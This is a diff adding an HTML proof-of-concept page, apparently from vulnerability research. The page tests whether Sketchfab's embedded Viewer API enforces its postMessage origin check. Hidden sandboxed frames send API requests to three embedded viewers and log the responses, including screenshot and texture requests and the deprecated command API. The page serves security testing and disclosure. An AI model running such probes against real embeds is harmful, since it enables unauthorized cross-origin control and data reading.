@@ -1,0 +1,73 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>i5734 Sketchfab embed Viewer API postMessage origin-check PoC</title>
+<body>
+<h1>i5734 - Sketchfab embed Viewer API postMessage origin-check PoC (public model e3c3072cab4b4ef2ba8bc796f588d1ef)</h1>
+<p>frame0 = embed with referrerpolicy="no-referrer" (api_version=1.12.1&amp;api_id=vuln1) = "victim" viewer.
+frame1 = same embed with default referrer (api_id=ctl1) = control (origin check should hold).
+frame2 = default embed with NO api_version = legacy command API.
+The page creates three sandboxed srcdoc child frames (opaque origin "null", a stand-in for any unrelated third-party
+frame embedded on the host page). They relay everything they receive back to this page's #log.</p>
+<iframe id="v-nr" referrerpolicy="no-referrer" width="320" height="200" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&api_id=vuln1&autostart=1"></iframe>
+<iframe id="v-ctl" width="320" height="200" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&api_id=ctl1&autostart=1"></iframe>
+<iframe id="d-ctl" width="320" height="200" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?autostart=1"></iframe>
+<pre id="log"></pre>
+<script>
+var L = [], pre = document.getElementById('log');
+function add(tag, o) { L.push(tag + ' ' + JSON.stringify(o)); pre.textContent = L.join('\n'); }
+function fidx(src) { for (var i = 0; i < window.frames.length; i++) { try { if (window.frames[i] === src) return i; } catch(e){} } return -1; }
+add('top-start', {href: location.href, origin: location.origin});
+window.addEventListener('message', function(e){
+  var d = e.data;
+  if (d && d.relay === true) { add('relay', {origin: e.origin, fromFrame: fidx(e.source), msg: d}); return; }
+  add('msg', {origin: e.origin, fromFrame: fidx(e.source), data: d});
+});
+function child(t, mode, iid, tag) {
+  var cnt = 0, inited = false, ri = 0;
+  var reqs = [['getFov', []], ['getCameraLookAt', []], ['getWireframe', []], ['getShadingStyle', []],
+              ['getTextureList', []], ['getEnvironment', []], ['getScreenShot', []],
+              ['setWireframe', [true, {color: '#ff0000'}]], ['setBackground', [{color: '#112233'}]],
+              ['lookat', [[3,4,5], [0,0,0], 0.1]], ['start', []], ['stop', []]];
+  function relay(o) { o.relay = true; parent.postMessage(o, '*'); }
+  window.addEventListener('message', function(e){
+    var d = e.data || {}, res = '';
+    try { res = JSON.stringify(d.results); if (res && res.length > 260) res = res.slice(0, 260) + '...(' + res.length + ' chars)'; } catch(_) {}
+    relay({ev: 'got', tag: tag, origin: e.origin, type: d.type || typeof e.data, instanceId: d.instanceId,
+           requestId: d.requestId, status: d.status, source: d.source, note: d.note, results: res});
+    if (mode === 'versioned' && d.type === 'api.initialize.result' && !inited) {
+      inited = true;
+      var iv = setInterval(function(){
+        if (ri >= reqs.length) { clearInterval(iv); return; }
+        var q = reqs[ri++];
+        try { parent.frames[t].postMessage({type: 'api.request', instanceId: iid, requestId: 'fin-' + q[0], member: q[0], arguments: q[1]}, '*'); }
+        catch(err) { relay({ev: 'senderr', m: String(err)}); }
+      }, 500);
+    }
+  });
+  setInterval(function(){
+    cnt++;
+    try {
+      if (mode === 'versioned') {
+        parent.frames[t].postMessage({type: 'api.initialize', requestId: 'init-' + tag + '-' + cnt, name: '1.12.1', instanceId: iid}, '*');
+      } else {
+        parent.frames[t].postMessage({command: 'lookat', eye: [0,8,8], target: [0,0,0], duration: 0.1}, '*');
+        parent.frames[t].postMessage({command: 'answer', status: 'probe', nonce: 'dep' + cnt, note: 'deprecated-api-any-origin'}, '*');
+      }
+    } catch(err) { relay({ev: 'senderr', m: String(err)}); }
+    relay({ev: 'tick', tag: tag, n: cnt, inited: inited});
+  }, 1000);
+  relay({ev: 'alive', tag: tag, origin: String(window.origin), href: location.href});
+}
+function spawn(id, t, mode, iid, tag) {
+  var f = document.createElement('iframe');
+  f.id = id; f.style.cssText = 'width:1px;height:1px;position:absolute;left:-9999px';
+  f.setAttribute('sandbox', 'allow-scripts');
+  f.srcdoc = '<body><scr' + 'ipt>(' + child.toString() + ')(' + t + ',"' + mode + '","' + iid + '","' + tag + '");</scr' + 'ipt></body>';
+  document.body.appendChild(f);
+}
+spawn('att-vnr', 0, 'versioned', 'vuln1', 'att-vnr');
+spawn('att-ctl', 1, 'versioned', 'ctl1', 'att-ctl');
+spawn('att-dep', 2, 'deprecated', '', 'att-dep');
+</script>
+</body>
